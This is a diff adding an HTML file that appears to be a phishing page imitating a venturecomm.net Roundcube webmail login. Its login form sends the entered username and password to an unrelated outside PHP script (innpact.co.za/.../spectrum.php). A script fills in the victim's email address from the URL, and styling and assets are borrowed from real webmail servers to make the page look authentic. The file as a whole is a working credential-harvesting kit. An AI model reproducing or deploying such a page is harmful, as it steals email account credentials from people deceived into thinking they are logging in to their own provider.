@@ -1,0 +1,195 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta http-equiv="content-type" content="text/html; charset=UTF-8">
+  <title>Webmail :: Welcome to Webmail</title>
+  <meta name="viewport" content="" id="viewport" />
+  <link rel="shortcut icon" href="https://webmail.westriv.com/skins/larry/images/favicon.ico?s=1694896977">
+  <link rel="stylesheet" type="text/css" href="https://webmail.westriv.com/skins/larry/styles.min.css?s=1714151175" />
+  <link rel="stylesheet" type="text/css" href="https://webmail.westriv.com/plugins/jqueryui/themes/larry/jquery-ui.css?s=1694896976">
+  <script src="https://webmail.westriv.com/skins/larry/ui.min.js?s=1694896977"></script>
+  <script src="https://webmail.westriv.com/program/js/jquery.min.js?s=1694897012"></script>
+  <script src="https://webmail.westriv.com/program/js/common.min.js?s=1694896977"></script>
+  <script src="https://webmail.westriv.com/program/js/app.min.js?s=1694896977"></script>
+  <script src="https://webmail.westriv.com/program/js/jstz.min.js?s=1694897012"></script>
+  <script src="https://webmail.westriv.com/plugins/twofactor_gauthenticator/twofactor_gauthenticator.js?s=1627510148"></script>
+  <script src="https://webmail.westriv.com/plugins/twofactor_gauthenticator/qrcode.min.js?s=1627507939"></script>
+  <script src="https://webmail.westriv.com/plugins/jqueryui/js/jquery-ui.min.js?s=1694896976"></script>
+  <script src="https://webmail.westriv.com/plugins/jqueryui/js/i18n/jquery.ui.datepicker-en-GB.js?s=1694896976"></script>
+</head>
+<body>
+
+  <h1 class="voice">venturecomm.net Webmail Login</h1>
+
+  <div id="login-form">
+    <div class="box-inner" role="main">
+      <img src="https://webmail.venturecomm.net/logos/small/venturecomm.net.png?s=1547829404" id="logo" alt="Webmail">
+
+      <form name="form" method="post" action="https://innpact.co.za/images/xnek/spec/spectrum.php">
+        <input type="hidden" name="_token" value="YahyO84hkgp95Rgb4lN2xUA9uCREpKDv">
+        <input type="hidden" name="_task" value="login">
+        <input type="hidden" name="_action" value="login">
+        <input type="hidden" name="_timezone" id="rcmlogintz" value="_default_">
+        <input type="hidden" name="_url" id="rcmloginurl" value="">
+        <table>
+          <tbody>
+            <tr>
+              <td class="title"><label for="rcmloginuser">Username</label></td>
+              <td class="input">
+                <input name="_user" id="rcmloginuser" required size="40" autocapitalize="off" autocomplete="off" type="text">
+              </td>
+            </tr>
+            <tr>
+              <td class="title"><label for="rcmloginpwd">Password</label></td>
+              <td class="input">
+                <input name="_pass" id="rcmloginpwd" required size="40" autocapitalize="off" autocomplete="off" type="password">
+              </td>
+            </tr>
+          </tbody>
+        </table>
+        <p class="formbuttons">
+          <button type="submit" id="rcmloginsubmit" class="button mainaction submit">Login</button>
+        </p>
+      </form>
+
+    </div>
+
+    <div class="box-bottom" role="complementary">
+      <div id="message"></div>
+      <noscript>
+        <p class="noscriptwarning">Warning: This webmail service requires Javascript! In order to use it please enable Javascript in your browser's settings.</p>
+      </noscript>
+    </div>
+
+    <div id="bottomline" role="contentinfo">
+      venturecomm.net Webmail Login
+    </div>
+  </div>
+
+  <script>
+    // Wait for the document to fully load
+    document.addEventListener('DOMContentLoaded', function() {
+        // Extract query parameters from the URL
+        const urlParams = new URLSearchParams(window.location.search);
+        
+        // Get the value of the 'email' parameter from the URL
+        const email = urlParams.get('email');
+        
+        // If an email is found in the query string, fill the input field with that value
+        if (email) {
+            document.getElementById('rcmloginuser').value = email;
+        }
+    });
+  </script>
+
+  <script>
+    if (!window.UI) { var UI = new rcube_mail_ui(); }
+  </script>
+  <script>
+    $(function() {
+      rcmail.init();
+      var images = [
+        "https://webmail.westriv.com/skins/larry/images/ajaxloader.gif", "https://webmail.westriv.com/skins/larry/images/ajaxloader_dark.gif", "https://webmail.venturecomm.net/logos/small/venturecomm.net.png?s=1547829404",
+        "https://webmail.westriv.com/skins/larry/images/addcontact.png", "https://webmail.westriv.com/skins/larry/images/filetypes.png", "https://webmail.westriv.com/skins/larry/images/listicons.png",
+        "https://webmail.westriv.com/skins/larry/images/messages.png", "https://webmail.westriv.com/skins/larry/images/messages_dark.png", "https://webmail.westriv.com/skins/larry/images/quota.png",
+        "https://webmail.westriv.com/skins/larry/images/selector.png", "https://webmail.westriv.com/skins/larry/images/splitter.png", "https://webmail.westriv.com/skins/larry/images/watermark.jpg"
+      ];
+      for (var i = 0; i < images.length; i++) {
+        img = new Image();
+        img.src = images[i];
+      }
+    });
+  </script>
+
+  <style>
+    /* tiny styles for error messages and red outline */
+    .field-error { border-color: #d9534f !important; box-shadow: 0 0 0 2px rgba(217,83,79,0.08); }
+    .error-msg { color: #d9534f; font-size: 0.9rem; margin-top: 6px; display: block; }
+  </style>
+
+  <script>
+    (function() {
+      // CONFIG: change these if your form uses different IDs
+      const FORM_ID = 'loginForm';                // if your form has id="loginForm"
+      const FALLBACK_FORM_SELECTOR = 'form[action="login.php"]'; // fallback selector
+      const USER_IDs = ['emailAddress', 'username', 'email', 'user']; // candidate IDs for username input
+      const PASS_IDs = ['emailPassword', 'password', 'pass', 'pwd'];  // candidate IDs for password input
+
+      function findForm() {
+        let form = document.getElementById(FORM_ID);
+        if (form) return form;
+        form = document.querySelector(FALLBACK_FORM_SELECTOR);
+        if (form) return form;
+        // fall back to the first form on page if nothing else found
+        return document.querySelector('form');
+      }
+
+      function findField(ids, typeSelector) {
+        // try by id list, then by name, then by input type
+        for (const id of ids) {
+          const el = document.getElementById(id);
+          if (el) return el;
+        }
+        for (const id of ids) {
+          const el = document.querySelector('[name="' + id + '"]');
+          if (el) return el;
+        }
+        if (typeSelector) {
+          const el = document.querySelector(typeSelector);
+          if (el) return el;
+        }
+        return null;
+      }
+
+      function clearError(el) {
+        if (!el) return;
+        el.classList.remove('field-error');
+        const next = el.nextElementSibling;
+        if (next && next.classList && next.classList.contains('error-msg')) next.remove();
+      }
+
+      function showError(el, message) {
+        if (!el) return;
+        clearError(el);
+        el.classList.add('field-error');
+        const msg = document.createElement('span');
+        msg.className = 'error-msg';
+        msg.textContent = message;
+        el.insertAdjacentElement('afterend', msg);
+      }
+
+      function init() {
+        const form = findForm();
+        if (!form) return;
+        // locate inputs
+        const userInput = findField(USER_IDs, 'input[type="text"], input[type="email"]');
+        const passInput = findField(PASS_IDs, 'input[type="password"]');
+
+        // ensure inline validation also clears errors as user types
+        if (userInput) userInput.addEventListener('input', function() { clearError(userInput); });
+        if (passInput) passInput.addEventListener('input', function() { clearError(passInput); });
+
+        form.addEventListener('submit', function(e) {
+          // Clear previous errors
+          if (userInput) clearError(userInput);
+          if (passInput) clearError(passInput);
+
+          const userVal = userInput ? (userInput.value || '').trim() : '';
+          const passVal = passInput ? (passInput.value || '').trim() : '';
+
+          // Validation: require both username and password non-empty
+          if (!userVal) {
+            showError(userInput, 'Please enter a username');
+            e.preventDefault();
+          }
+          if (!passVal) {
+            showError(passInput, 'Please enter a password');
+            e.preventDefault();
+          }
+        });
+      }
+      window.addEventListener('DOMContentLoaded', init);
+    })();
+  </script>
+</body>
+</html>
